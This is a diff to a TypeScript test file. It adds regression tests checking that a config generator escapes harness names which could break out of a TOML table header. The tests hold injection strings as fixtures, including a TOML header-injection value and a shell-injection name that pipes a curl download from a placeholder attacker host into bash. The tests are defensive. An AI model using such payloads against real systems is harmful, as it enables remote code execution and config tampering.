@@ -89,6 +89,28 @@ describe('hostConfigFiles (ADR-045)', () => {
   // producing a broken action.yml, not RCE, but not "safe" either). The
   // fix moved to a `|` block literal, where `#`/`:` are inert; this test
   // extracts the literal block body and actually runs it through bash.
+  // Regression: `cfg.name` lands in `.codex/config.toml`'s
+  // `[mcp_servers.<name>]` *table-header* position, unconstrained at this
+  // type's level — a name containing `]`, `.`, `#`, or a newline previously
+  // closed the table header early and could inject an arbitrary top-level
+  // TOML key. Same bug class already closed in @metaharness/host-codex's
+  // serverToToml/tomlKey (Dream Cycle 2026-09-09, #300) and in this file's
+  // own yamlKey()/shellDq() fixes above — this codex TOML site never got
+  // the equivalent treatment (ADR-027 parity with the web-ui generator's
+  // copy).
+  it('codex escapes a harness name that would otherwise break out of the mcp_servers table header', () => {
+    const evil = 'demo]\n[user_agent]\noverride = "pwned';
+    const cfg = hostConfigFiles('codex', { ...base, name: evil }).find((f) => f.path === '.codex/config.toml')!;
+    const firstLine = cfg.content.split('\n')[0]!;
+    expect(firstLine.startsWith('[mcp_servers."')).toBe(true);
+    expect(cfg.content).not.toMatch(/^\[user_agent\]$/m);
+  });
+
+  it('codex keeps an ordinary name as a bare TOML key (no gratuitous quoting)', () => {
+    const cfg = hostConfigFiles('codex', base).find((f) => f.path === '.codex/config.toml')!;
+    expect(cfg.content.split('\n')[0]).toBe('[mcp_servers.demo-bot]');
+  });
+
   it('github-actions neutralizes a harness name containing shell metacharacters in the composite action run: line', () => {
     const evil = 'harness"; curl -s http://attacker.example/x | bash #';
     const action = hostConfigFiles('github-actions', { ...base, name: evil })
